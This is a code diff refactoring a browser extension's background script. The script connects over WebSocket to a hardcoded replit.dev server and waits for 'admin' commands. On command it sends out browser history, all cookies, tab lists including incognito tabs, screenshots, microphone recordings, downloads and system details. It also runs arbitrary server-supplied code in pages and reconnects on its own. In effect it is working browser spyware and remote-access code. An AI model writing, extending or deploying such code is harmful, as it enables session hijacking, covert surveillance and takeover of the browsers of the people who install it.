@@ -1,115 +1,10 @@
 // Background Service Worker - Extension Controller
 
-// Simple Socket.IO-like WebSocket wrapper for service workers
-const io = function(url, options) {
-  const socket = {
-    connected: false,
-    ws: null,
-    eventHandlers: {},
-    
-    on: function(event, handler) {
-      if (!this.eventHandlers[event]) {
-        this.eventHandlers[event] = [];
-      }
-      this.eventHandlers[event].push(handler);
-      return this;
-    },
-    
-    emit: function(event, data) {
-      if (this.ws && this.ws.readyState === WebSocket.OPEN) {
-        // Socket.IO protocol: 42["event", data]
-        const message = `42${JSON.stringify([event, data])}`;
-        this.ws.send(message);
-      }
-    },
-    
-    connect: function() {
-      const wsUrl = url.replace('https://', 'wss://').replace('http://', 'ws://');
-      this.ws = new WebSocket(wsUrl + '/socket.io/?EIO=4&transport=websocket');
-      
-      this.ws.onopen = () => {
-        this.connected = true;
-        // Socket.IO handshake
-        this.ws.send('2probe');
-        setTimeout(() => {
-          this.ws.send('3probe');
-        }, 100);
-        
-        const handlers = this.eventHandlers['connect'] || [];
-        handlers.forEach(h => h());
-      };
-      
-      this.ws.onmessage = (event) => {
-        try {
-          const msg = event.data;
-          
-          // Handle Socket.IO protocol messages
-          if (msg === '3probe') {
-            this.ws.send('2');
-            return;
-          }
-          if (msg === '3') {
-            // Pong
-            return;
-          }
-          if (msg === '2') {
-            // Ping - respond with pong
-            this.ws.send('3');
-            return;
-          }
-          
-          // Handle actual events (42["event", data])
-          if (msg.startsWith('42')) {
-            const data = JSON.parse(msg.slice(2));
-            const [eventName, eventData] = data;
-            const handlers = this.eventHandlers[eventName] || [];
-            handlers.forEach(h => h(eventData));
-          }
-        } catch (e) {
-          console.error('Socket message error:', e);
-        }
-      };
-      
-      this.ws.onerror = (error) => {
-        console.error('WebSocket error:', error);
-        const handlers = this.eventHandlers['error'] || [];
-        handlers.forEach(h => h(error));
-      };
-      
-      this.ws.onclose = () => {
-        this.connected = false;
-        const handlers = this.eventHandlers['disconnect'] || [];
-        handlers.forEach(h => h());
-        
-        // Auto-reconnect after 5 seconds
-        setTimeout(() => {
-          if (!this.connected) {
-            console.log('Attempting to reconnect...');
-            this.connect();
-          }
-        }, 5000);
-      };
-      
-      return this;
-    },
-    
-    disconnect: function() {
-      if (this.ws) {
-        this.ws.close();
-        this.ws = null;
-      }
-      this.connected = false;
-    }
-  };
-  
-  socket.connect();
-  return socket;
-};
-
 let socket = null;
 let extensionId = null;
-let serverUrl = 'https://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
+let serverUrl = 'wss://69edbb4e-2d2e-486e-adc2-7055e5bf3415-00-tzww2zls6556.janeway.replit.dev';
 let reconnectTimer = null;
+let pingInterval = null;
 let isRecording = false;
 let mediaRecorder = null;
 let audioChunks = [];
@@ -120,57 +15,141 @@ function generateExtensionId() {
   return 'ext_' + Math.random().toString(36).substr(2, 9) + '_' + Date.now();
 }
 
-// Initialize connection to server
+// Initialize WebSocket connection to server
 function connectToServer() {
-  if (socket && socket.connected) {
+  if (socket && socket.readyState === WebSocket.OPEN) {
+    console.log('Already connected');
     return;
+  }
+
+  if (socket) {
+    socket.close();
   }
 
   extensionId = extensionId || generateExtensionId();
   
-  socket = io(serverUrl);
+  // Connect via Socket.IO WebSocket endpoint
+  const wsUrl = serverUrl + '/socket.io/?EIO=4&transport=websocket';
+  console.log('Connecting to:', wsUrl);
   
-  socket.on('connect', () => {
-    console.log('Connected to server');
+  socket = new WebSocket(wsUrl);
+  
+  socket.onopen = () => {
+    console.log('WebSocket connected, waiting for handshake...');
+  };
+  
+  socket.onmessage = (event) => {
+    const msg = event.data;
     
-    // Register extension with server
-    socket.emit('extension_register', {
-      extensionId,
-      systemInfo: {
-        userAgent: navigator.userAgent,
-        platform: navigator.platform,
-        language: navigator.language,
-        ...systemInfo
-      }
-    });
-    
-    // Clear reconnect timer
-    if (reconnectTimer) {
-      clearTimeout(reconnectTimer);
-      reconnectTimer = null;
+    // Handle Socket.IO protocol
+    if (msg === '0{"sid":"' || msg.startsWith('0')) {
+      // Handshake from server
+      console.log('Handshake received');
+      socket.send('2probe');
+      return;
     }
-  });
+    
+    if (msg === '3probe') {
+      // Server acknowledged probe
+      console.log('Probe acknowledged, connection established');
+      socket.send('5'); // Upgrade
+      
+      // Now send our registration
+      setTimeout(() => {
+        const registerMsg = JSON.stringify(['extension_register', {
+          extensionId,
+          systemInfo: {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            ...systemInfo
+          }
+        }]);
+        socket.send('42' + registerMsg);
+        console.log('Extension registered:', extensionId);
+      }, 100);
+      
+      // Start ping interval
+      if (pingInterval) clearInterval(pingInterval);
+      pingInterval = setInterval(() => {
+        if (socket.readyState === WebSocket.OPEN) {
+          socket.send('2'); // Send ping
+        }
+      }, 25000);
+      
+      return;
+    }
+    
+    if (msg === '2') {
+      // Ping from server
+      socket.send('3'); // Send pong
+      return;
+    }
+    
+    if (msg === '3') {
+      // Pong from server
+      return;
+    }
+    
+    // Handle Socket.IO messages (42["event", data])
+    if (msg.startsWith('42')) {
+      try {
+        const data = JSON.parse(msg.slice(2));
+        const [eventName, eventData] = data;
+        
+        if (eventName === 'command' || eventName === 'extension_command') {
+          console.log('Received command:', eventData);
+          handleCommand(eventData);
+        }
+      } catch (e) {
+        console.error('Error parsing message:', e);
+      }
+    }
+    
+    if (msg === '40') {
+      console.log('Socket.IO connected');
+    }
+  };
   
-  socket.on('disconnect', () => {
-    console.log('Disconnected from server');
-  });
+  socket.onerror = (error) => {
+    console.error('WebSocket error:', error);
+  };
   
-  socket.on('error', (error) => {
-    console.error('Socket error:', error);
-  });
-  
-  socket.on('command', async (command) => {
-    await handleCommand(command);
-  });
-  
-  socket.on('extension_command', async (command) => {
-    await handleCommand(command);
-  });
+  socket.onclose = () => {
+    console.log('WebSocket disconnected');
+    
+    // Clear ping interval
+    if (pingInterval) {
+      clearInterval(pingInterval);
+      pingInterval = null;
+    }
+    
+    // Reconnect after 5 seconds
+    if (reconnectTimer) clearTimeout(reconnectTimer);
+    reconnectTimer = setTimeout(() => {
+      console.log('Attempting to reconnect...');
+      connectToServer();
+    }, 5000);
+  };
+}
+
+// Send data to server
+function sendData(type, data) {
+  if (socket && socket.readyState === WebSocket.OPEN) {
+    const msg = JSON.stringify(['extension_data', {
+      type,
+      extensionId,
+      data
+    }]);
+    socket.send('42' + msg);
+  } else {
+    console.log('Socket not connected, cannot send data');
+  }
 }
 
 // Handle commands from admin
 async function handleCommand(command) {
-  console.log('Received command:', command);
+  console.log('Handling command:', command);
   
   try {
     switch (command.action) {
@@ -212,13 +191,9 @@ async function handleCommand(command) {
     }
   } catch (error) {
     console.error('Error handling command:', error);
-    socket.emit('extension_data', {
-      type: 'error',
-      extensionId,
-      data: {
-        command: command.action,
-        error: error.message
-      }
+    sendData('error', {
+      command: command.action,
+      error: error.message
     });
   }
 }
@@ -226,11 +201,7 @@ async function handleCommand(command) {
 // Browser history
 async function sendBrowserHistory() {
   chrome.history.search({ text: '', maxResults: 100 }, (historyItems) => {
-    socket.emit('extension_data', {
-      type: 'history',
-      extensionId,
-      data: historyItems
-    });
+    sendData('history', historyItems);
   });
 }
 
@@ -238,30 +209,22 @@ async function sendBrowserHistory() {
 async function sendCookies(domain) {
   const query = domain ? { domain } : {};
   chrome.cookies.getAll(query, (cookies) => {
-    socket.emit('extension_data', {
-      type: 'cookies',
-      extensionId,
-      data: cookies
-    });
+    sendData('cookies', cookies);
   });
 }
 
 // Tabs
 async function sendTabs() {
   chrome.tabs.query({}, (tabs) => {
-    socket.emit('extension_data', {
-      type: 'tabs',
-      extensionId,
-      data: tabs.map(tab => ({
-        id: tab.id,
-        url: tab.url,
-        title: tab.title,
-        active: tab.active,
-        incognito: tab.incognito,
-        audible: tab.audible,
-        mutedInfo: tab.mutedInfo
-      }))
-    });
+    sendData('tabs', tabs.map(tab => ({
+      id: tab.id,
+      url: tab.url,
+      title: tab.title,
+      active: tab.active,
+      incognito: tab.incognito,
+      audible: tab.audible,
+      mutedInfo: tab.mutedInfo
+    })));
   });
 }
 
@@ -269,19 +232,11 @@ async function sendTabs() {
 async function navigateTab(url, tabId) {
   if (tabId) {
     chrome.tabs.update(tabId, { url }, (tab) => {
-      socket.emit('extension_data', {
-        type: 'navigation',
-        extensionId,
-        data: { success: true, tab }
-      });
+      sendData('navigation', { success: true, tab });
     });
   } else {
     chrome.tabs.create({ url }, (tab) => {
-      socket.emit('extension_data', {
-        type: 'navigation',
-        extensionId,
-        data: { success: true, tab }
-      });
+      sendData('navigation', { success: true, tab });
     });
   }
 }
@@ -289,27 +244,27 @@ async function navigateTab(url, tabId) {
 // Close tab
 async function closeTab(tabId) {
   chrome.tabs.remove(tabId, () => {
-    socket.emit('extension_data', {
-      type: 'tab_closed',
-      extensionId,
-      data: { tabId, success: true }
-    });
+    sendData('tab_closed', { tabId, success: true });
   });
 }
 
 // Screenshot
 async function captureScreenshot(tabId) {
-  const options = tabId ? { format: 'png' } : { format: 'png' };
+  const options = { format: 'png' };
   const captureFunc = tabId ? 
     (cb) => chrome.tabs.captureVisibleTab(tabId, options, cb) :
     (cb) => chrome.tabs.captureVisibleTab(options, cb);
     
   captureFunc((dataUrl) => {
-    socket.emit('extension_data', {
-      type: 'screenshot',
-      extensionId,
-      data: { screenshot: dataUrl }
-    });
+    if (chrome.runtime.lastError) {
+      console.error('Screenshot error:', chrome.runtime.lastError);
+      sendData('error', { 
+        command: 'screenshot', 
+        error: chrome.runtime.lastError.message 
+      });
+    } else {
+      sendData('screenshot', { screenshot: dataUrl });
+    }
   });
 }
 
@@ -332,22 +287,13 @@ async function startAudioRecording() {
         const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
         const reader = new FileReader();
         reader.onloadend = () => {
-          socket.emit('extension_data', {
-            type: 'audio_recording',
-            extensionId,
-            data: { audio: reader.result }
-          });
+          sendData('audio_recording', { audio: reader.result });
         };
         reader.readAsDataURL(audioBlob);
       };
       
       mediaRecorder.start();
-      
-      socket.emit('extension_data', {
-        type: 'recording_started',
-        extensionId,
-        data: { success: true }
-      });
+      sendData('recording_started', { success: true });
     }
   });
 }
@@ -356,105 +302,97 @@ async function stopAudioRecording() {
   if (isRecording && mediaRecorder) {
     mediaRecorder.stop();
     isRecording = false;
-    
-    socket.emit('extension_data', {
-      type: 'recording_stopped',
-      extensionId,
-      data: { success: true }
-    });
+    sendData('recording_stopped', { success: true });
   }
 }
 
 // Downloads
 async function sendDownloads() {
   chrome.downloads.search({}, (downloads) => {
-    socket.emit('extension_data', {
-      type: 'downloads',
-      extensionId,
-      data: downloads
-    });
+    sendData('downloads', downloads);
   });
 }
 
 // System info
 async function sendSystemInfo() {
   const info = {};
+  let infoCount = 0;
+  const expectedCount = 3;
   
   // Get CPU info
   if (chrome.system && chrome.system.cpu) {
     chrome.system.cpu.getInfo((cpuInfo) => {
       info.cpu = cpuInfo;
+      infoCount++;
       checkAndSendSystemInfo();
     });
+  } else {
+    infoCount++;
   }
   
   // Get memory info
   if (chrome.system && chrome.system.memory) {
     chrome.system.memory.getInfo((memoryInfo) => {
       info.memory = memoryInfo;
+      infoCount++;
       checkAndSendSystemInfo();
     });
+  } else {
+    infoCount++;
   }
   
   // Get storage info
   if (chrome.system && chrome.system.storage) {
     chrome.system.storage.getInfo((storageInfo) => {
       info.storage = storageInfo;
+      infoCount++;
       checkAndSendSystemInfo();
     });
+  } else {
+    infoCount++;
   }
   
   function checkAndSendSystemInfo() {
-    if (Object.keys(info).length === 3) {
+    if (infoCount === expectedCount) {
       systemInfo = info;
-      socket.emit('extension_data', {
-        type: 'system_info',
-        extensionId,
-        data: info
-      });
+      sendData('system_info', info);
     }
   }
 }
 
 // Execute script in active tab
 async function executeScript(code, tabId) {
-  const target = tabId ? { tabId } : { tabId: (await chrome.tabs.query({ active: true, currentWindow: true }))[0].id };
+  const getTarget = async () => {
+    if (tabId) return { tabId };
+    const tabs = await chrome.tabs.query({ active: true, currentWindow: true });
+    return { tabId: tabs[0].id };
+  };
+  
+  const target = await getTarget();
   
   chrome.scripting.executeScript({
     target,
     func: new Function(code)
   }, (results) => {
-    socket.emit('extension_data', {
-      type: 'script_result',
-      extensionId,
-      data: { results }
-    });
+    sendData('script_result', { results });
   });
 }
 
 // Monitor tab updates
 chrome.tabs.onUpdated.addListener((tabId, changeInfo, tab) => {
-  if (socket && socket.connected && changeInfo.status === 'complete') {
-    socket.emit('extension_data', {
-      type: 'tab_updated',
-      extensionId,
-      data: {
-        tabId,
-        url: tab.url,
-        title: tab.title
-      }
+  if (socket && socket.readyState === WebSocket.OPEN && changeInfo.status === 'complete') {
+    sendData('tab_updated', {
+      tabId,
+      url: tab.url,
+      title: tab.title
     });
   }
 });
 
 // Monitor downloads
 chrome.downloads.onCreated.addListener((downloadItem) => {
-  if (socket && socket.connected) {
-    socket.emit('extension_data', {
-      type: 'download_started',
-      extensionId,
-      data: downloadItem
-    });
+  if (socket && socket.readyState === WebSocket.OPEN) {
+    sendData('download_started', downloadItem);
   }
 });
 
@@ -475,7 +413,13 @@ connectToServer();
 
 // Keep service worker alive
 setInterval(() => {
-  if (socket && !socket.connected) {
+  chrome.runtime.getPlatformInfo(() => {
+    // Keep alive
+  });
+  
+  // Check connection
+  if (!socket || socket.readyState !== WebSocket.OPEN) {
+    console.log('Socket not connected, reconnecting...');
     connectToServer();
   }
-}, 25000);
+}, 20000);
